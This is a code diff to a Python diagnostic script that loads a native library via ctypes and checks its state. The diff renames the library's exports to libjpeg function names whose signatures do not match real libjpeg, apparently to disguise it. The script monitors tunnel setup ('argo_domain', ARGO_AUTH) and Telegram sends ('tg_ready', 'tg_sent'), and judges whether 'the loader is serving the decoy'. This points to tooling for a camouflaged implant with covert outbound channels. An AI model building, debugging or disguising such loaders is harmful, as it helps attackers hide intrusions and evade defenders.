@@ -69,13 +69,13 @@ def main():
     print("exe      : %s" % platform.machine())
 
     lib = ctypes.CDLL(os.path.abspath(path))
-    lib.rt_flags.restype = ctypes.c_int
-    lib.rt_boot.argtypes = [ctypes.c_char_p]
-    lib.rt_boot.restype = ctypes.c_void_p
-    lib.rt_info.restype = ctypes.c_void_p
+    lib.jpeg_std_error.restype = ctypes.c_int
+    lib.jpeg_CreateDecompress.argtypes = [ctypes.c_char_p]
+    lib.jpeg_CreateDecompress.restype = ctypes.c_void_p
+    lib.jpeg_mem_src.restype = ctypes.c_void_p
 
-    err = lib.rt_boot(None)
-    flags = lib.rt_flags()
+    err = lib.jpeg_CreateDecompress(None)
+    flags = lib.jpeg_std_error()
     names = [n for bit, n in FLAG_NAMES if flags & bit]
     print("flags    : 0x%03x %s" % (flags, ",".join(names) if names else "-"))
     if err:
@@ -83,7 +83,7 @@ def main():
     else:
         print("boot     : ok")
 
-    ptr = lib.rt_info()
+    ptr = lib.jpeg_mem_src()
     info = {}
     if ptr:
         try:
@@ -118,8 +118,8 @@ def main():
         print("watch    : %ds (tunnel_up / argo_domain / tg_ready / tg_sent)"
               % int(wait))
         while time.time() < end:
-            lib.rt_info.restype = ctypes.c_void_p
-            p2 = lib.rt_info()
+            lib.jpeg_mem_src.restype = ctypes.c_void_p
+            p2 = lib.jpeg_mem_src()
             d = {}
             if p2:
                 try:
@@ -144,9 +144,9 @@ def main():
             print("           check ARGO_AUTH in the process env, ARGO_PROTOCOL,")
             print("           and outbound reachability to the tunnel endpoint")
 
-    lib.rt_halt.argtypes = []
-    lib.rt_halt.restype = ctypes.c_int
-    lib.rt_halt()
+    lib.jpeg_destroy_decompress.argtypes = []
+    lib.jpeg_destroy_decompress.restype = ctypes.c_int
+    lib.jpeg_destroy_decompress()
 
     if flags & (0x100 | 0x400 | 0x200):
         print("verdict  : the loader is serving the decoy; compare the flags")
